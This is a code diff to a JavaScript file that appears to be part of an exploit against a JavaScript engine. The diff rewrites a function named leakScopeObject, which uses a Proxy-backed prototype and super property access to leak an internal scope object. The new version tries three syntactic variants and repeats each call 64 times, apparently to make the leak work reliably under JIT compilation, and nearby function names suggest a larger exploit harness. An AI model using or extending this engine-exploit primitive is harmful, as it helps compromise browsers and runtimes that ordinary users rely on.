@@ -618,23 +618,41 @@ function startAttempt() {
 }
 
 function leakScopeObject() {
-  class Leaker {
-    leak() {
-      return super.foo;
-    }
-  }
-  Leaker.prototype.__proto__ = new Proxy(
-    {},
-    {
-      get: function (target, property, receiver) {
-        return receiver;
-      },
+  const variants = [
+    class {
+      leak() {
+        return super.foo;
+      }
     },
-  );
-  const leak = Leaker.prototype.leak;
-  return (function () {
-    return leak();
-  })();
+    class {
+      leak() {
+        return super["foo"];
+      }
+    },
+    class {
+      leak() {
+        return super["f" + "oo"];
+      }
+    },
+  ];
+
+  for (const Leaker of variants) {
+    Leaker.prototype.__proto__ = new Proxy(
+      {},
+      {
+        get(target, property, receiver) {
+          return receiver;
+        },
+      },
+    );
+
+    const leak = Leaker.prototype.leak;
+    let result;
+    for (let i = 0; i < 64; i++) result = leak();
+    if (result !== undefined && result !== null) return result;
+  }
+
+  return undefined;
 }
 
 function prepareSymbolWrapper(F) {
